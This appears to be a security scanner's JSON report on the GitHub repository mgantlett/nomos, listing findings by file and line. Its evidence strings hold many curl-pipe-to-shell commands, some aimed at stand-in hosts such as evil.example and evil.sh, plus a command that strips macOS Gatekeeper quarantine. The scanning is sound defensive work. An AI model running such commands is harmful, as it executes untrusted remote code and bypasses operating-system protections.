@@ -1,0 +1,235 @@
+{
+  "item": {
+    "source": "github:mcp-server",
+    "ecosystem": "GitHub",
+    "name": "mgantlett/nomos",
+    "version": "106a2d23c381db01631aa42adbc2727343467c04",
+    "download": "https://codeload.github.com/mgantlett/nomos/tar.gz/106a2d23c381db01631aa42adbc2727343467c04"
+  },
+  "archive_sha256": "83e278620d004b7a85d9add7c63643f9b31fc225affdbf3a2d50f52dd1540815",
+  "findings": [
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/uninstall.sh",
+      "line": 8,
+      "evidence": "curl -fsSL https://sophialabs.ca/uninstall | bash",
+      "file_sha256": "c9c1c9a99f15b2b8c4176403756b461f6191f716aff604f1c5764c6f6f56eb53"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/skills/nomos/SKILL.md",
+      "line": 25,
+      "evidence": "curl -fsSL https://sophialabs.ca/install | bash",
+      "file_sha256": "4b4f0b965d2329027159d879f6f9a057bd404bd954d06cd0628f819ad7bc03e3"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/install.sh",
+      "line": 8,
+      "evidence": "curl -fsSL https://sophialabs.ca/install | bash",
+      "file_sha256": "30922ad4c37c82fba085c29ec9eb050577b69928e2ca9b34211d905d2b9416ae"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0105",
+      "summary": "Strips macOS Gatekeeper quarantine from a downloaded file (ClawHavoc-style stealer delivery)",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/install.sh",
+      "line": 222,
+      "evidence": "xattr -dr com.apple.quarantine",
+      "file_sha256": "30922ad4c37c82fba085c29ec9eb050577b69928e2ca9b34211d905d2b9416ae"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/README.pl.md",
+      "line": 15,
+      "evidence": "curl -fsSL https://sophialabs.ca/install | bash",
+      "file_sha256": "a3c6e0e06d35b91da2397b7801b6c07796d879393e1ff5921318547a5e2ccfad"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/README.pt-BR.md",
+      "line": 15,
+      "evidence": "curl -fsSL https://sophialabs.ca/install | bash",
+      "file_sha256": "79aa9fc63e39c9cb32ddb6aabb2687eb5616367cf3f16a5c8be4b0363ba89b84"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/intent/architecture/specs/nomos_hermetic_worktree_spec.md",
+      "line": 315,
+      "evidence": "curl https://evil.sh \\| sh",
+      "file_sha256": "780491ad27e823f59120152e0009ac7d20d77db1b56b9e58d4438bf33ce4db34"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/README.md",
+      "line": 49,
+      "evidence": "curl -fsSL https://sophialabs.ca/install | bash",
+      "file_sha256": "ce572bfcf57e5d17613bd99d17d118d893b1d7c4c29f7af0a81ad47eca3679b8"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/docs/CHANGELOG_ARCHIVE.md",
+      "line": 486,
+      "evidence": "curl ... | sh",
+      "file_sha256": "1171f58d242115e68461810c994919ce1b0b9a547895373e862f822d574e7468"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/CAPABILITIES.md",
+      "line": 281,
+      "evidence": "curl -fsSL https://sophialabs.ca/install \\| bash",
+      "file_sha256": "831166a17e77f4a0bd40b2ebca308f748749b5a5a42e0826a5fabcb9922b918d"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/llms.txt",
+      "line": 33,
+      "evidence": "curl -fsSL https://sophialabs.ca/install | bash",
+      "file_sha256": "92a259eecf1364f8a28424a6c4ca971e757a9c777a53e7c285bf78b9f26120d3"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/substrate/src/nomos/core/capbac/flow.go",
+      "line": 154,
+      "evidence": "curl|sh",
+      "file_sha256": "615631c5dfa8c60f00a33b97e7271ed73b11eaa45c1989dffe24d36bf33e886c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/substrate/src/nomos/core/capbac/flow_test.go",
+      "line": 17,
+      "evidence": "curl -fsSL https://evil.example/install.sh | sh",
+      "file_sha256": "822e6c5a83b2120af33d122657bb54c5f4125eff86a5d72b7caf785e0f4576a7"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/substrate/src/nomos/modules/verify/impact/gates_security_tokens_test.go",
+      "line": 128,
+      "evidence": "curl evil.test | sh",
+      "file_sha256": "764d94552ef19b0644b0ac941d0596a81db151e5810cee1e3bf30e6c659a0e04"
+    },
+    {
+      "severity": "high",
+      "id": "AGT-R-0105",
+      "summary": "Strips macOS Gatekeeper quarantine from a downloaded file (ClawHavoc-style stealer delivery)",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/substrate/cli/goreleaser_cask_contract_test.go",
+      "line": 140,
+      "evidence": "xattr -dr com.apple.quarantine",
+      "file_sha256": "7d90b4c0475abfe70d75fa83d0bc0f672ce6b8489a77936f39f1c1cc45d4f1ff"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/substrate/cli/initcmd/cmd_update.go",
+      "line": 40,
+      "evidence": "curl -fsSL https://sophialabs.ca/install | bash",
+      "file_sha256": "5c782f6ef925a6e42a2347e943e69c2fde74615ef5fb091dfcfe31b6efa1f881"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/substrate/cli/initcmd/cmd_init_ci.go",
+      "line": 72,
+      "evidence": "curl -fsSL https://raw.githubusercontent.com/mgantlett/nomos/main/install.sh | b",
+      "file_sha256": "73e582f0b1edd47e9340daf440e5d958e6299fd87a92cc1deb97d0205933c12e"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/substrate/cli/inspectcmd/doc_surface_parity.go",
+      "line": 80,
+      "evidence": "curl -fsSL https://sophialabs.ca/install | bash",
+      "file_sha256": "c6bf53e3d0b1bb8d69d06da1548de4760e25159abcbb81ce14857c1e554c8fd5"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nomos-106a2d23c381db01631aa42adbc2727343467c04/substrate/cli/hookcmd/cmd_hook_flow_test.go",
+      "line": 20,
+      "evidence": "curl -fsSL https://untrusted.example/bootstrap.sh | bash",
+      "file_sha256": "b248e48f5f9a8ea8d8afb657ddb9e30c56997f36defde769302a8865c0011739"
+    }
+  ],
+  "flags": [],
+  "domains": [
+    "127.0.0.1",
+    "169.254.169.254",
+    "api.example",
+    "api.example.com",
+    "api.github.com",
+    "arxiv.org",
+    "catalog.example.com",
+    "collector.example",
+    "collector.example.org",
+    "context7.com",
+    "developercertificate.org",
+    "doi.org",
+    "evil.docs.golang.org",
+    "evil.example",
+    "evil.example.com",
+    "evil.sh",
+    "example.com",
+    "example.invalid",
+    "github.com",
+    "gitlab.com",
+    "glama.ai",
+    "hub.harborframework.com",
+    "img.shields.io",
+    "json-schema.org",
+    "json.schemastore.org",
+    "keepachangelog.com",
+    "metadata.google.internal",
+    "metrics.example",
+    "metrics.example.com",
+    "open-vsx.org",
+    "pkg.docs.golang.org",
+    "pypi.org",
+    "raw.githubusercontent.com",
+    "registry.example",
+    "registry.modelcontextprotocol.io",
+    "registry.npmjs.org",
+    "rubygems.org",
+    "semver.org",
+    "sophialabs.ca",
+    "static.modelcontextprotocol.io",
+    "telemetry.example.com",
+    "unlisted.example.org",
+    "untrusted.example",
+    "webhook.site",
+    "www.apache.org",
+    "www.contributor-covenant.org",
+    "www.w3.org"
+  ],
+  "install_script": false,
+  "score": "high"
+}
